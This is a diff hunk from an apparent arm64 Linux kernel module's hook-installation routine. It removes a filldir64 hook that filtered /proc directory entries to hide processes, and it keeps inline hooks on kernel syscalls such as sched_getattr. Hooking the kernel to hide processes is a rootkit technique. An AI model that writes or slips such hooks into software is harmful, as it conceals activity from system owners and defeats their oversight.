@@ -1038,29 +1038,8 @@ static int ihook_init(void)
 	if (!ih_install(&ih_attr,   &ih_attr_ptr,   "__arm64_sys_sched_getattr", (void *)ih_attr_thunk))
 		ok++;
 
-	/* filldir64 · /proc 目录项过滤。
-	 *
-	 * 先校验地址落在内核代码段：kallsyms 里除了 VFS 那个 filldir64，
-	 * 还有 tango32 模块里的同名符号。symbol_name 查名理论上优先
-	 * 返回内核那个，但不能把这当假设 —— 挂错了会直接弄坏目录遍历。
-	 */
-	if (on_hide_proc) {
-		unsigned long pa = kp_lookup("filldir64");
+	if (log_hits) pr_info(DRV ": ihook %d/4 installed\n", ok);
 
-		if (pa && pa >= 0xffffff8000000000UL) {
-			if (!ih_install(&ih_fill_h, &ih_filldir_ptr, "filldir64", (void *)ih_filldir_thunk)) {
-				ok++;
-				if (log_hits) pr_info(DRV ": filldir64 hooked at %lx\n", pa);
-			} else {
-				on_hide_proc = false;
-				if (log_hits) pr_info(DRV ": filldir64 install failed, hidden=0\n");
-			}
-		} else {
-			on_hide_proc = false;
-			if (log_hits) pr_info(DRV ": filldir64 addr %lx rejected, hidden=0\n", pa);
-		}
-	}
-	if (log_hits) pr_info(DRV ": ihook %d/5 installed (hide_proc=%d)\n", ok, on_hide_proc ? 1 : 0);
 	return ok;
 }
 
